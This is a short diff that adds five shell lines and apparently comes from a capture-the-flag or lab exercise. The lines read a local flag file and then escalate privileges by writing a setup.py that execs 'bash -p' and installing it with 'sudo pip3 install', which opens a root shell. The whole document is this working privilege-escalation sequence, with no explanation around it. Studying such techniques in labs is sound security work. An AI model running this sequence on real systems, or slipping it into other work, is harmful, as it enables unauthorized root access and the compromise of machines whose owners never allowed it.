@@ -1,0 +1,5 @@
+cat local.txt
+
+TF=$(mktemp -d)
+echo "import os; os.execl('/bin/bash', 'bash', '-p')" > $TF/setup.py
+sudo /usr/bin/pip3 install $TF
